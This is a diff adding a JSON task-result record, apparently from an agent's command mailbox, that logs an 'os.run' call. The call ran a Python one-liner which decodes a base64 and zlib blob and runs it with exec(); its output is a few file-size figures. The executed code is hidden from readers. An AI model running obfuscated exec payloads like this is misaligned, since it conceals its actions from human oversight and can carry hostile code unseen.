@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261203-swprep-001",
+  "replyTo": "task-20261203-swprep-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T09:45:55.329970+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNp1UD1PwzAQ3f0rvJ2tOlZSSoZImRAdEDCxtVXlJJdilMTGdlrBr8cxCBZqyT7fx3t694gerXGB+rmxzrTovaAm3kZ5LDfEu5bW1MFdtX/Q0+yzJ+y02vuLsllelHK0GyC9cTSISY1I9UR3DAqZgwBfABcM1vJ2SdbADxWh8Zj/GSPdEeiKJp4VBflmT5AAf9qkmye2g74fLZ4ia/axPN6DCDFqEFFv/PQucvjqHJvFMnDuFwWtGrC+2eRVtl6K76lfgjAH0SobZodHMwc7h/rFzSiCHjHmdZnzpMI6PQUG2y2IpHHxSVoVXuUJg9efyAynuv+tat/rIRVx8EizgpMmbv5trGzKDU6t6eKAxYld8cMXyQUBrgEuHaqOcS47TEBOrkGLhT6iLhF0cTogazj50f94/xwXGCKw4Zx8AUhgmnU=')).decode())\nFF s1 14132\nFF s2 14066\nLEN 18844\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-131555.log",
+    "duration_ms": 2397,
+    "success": true
+  }
+}
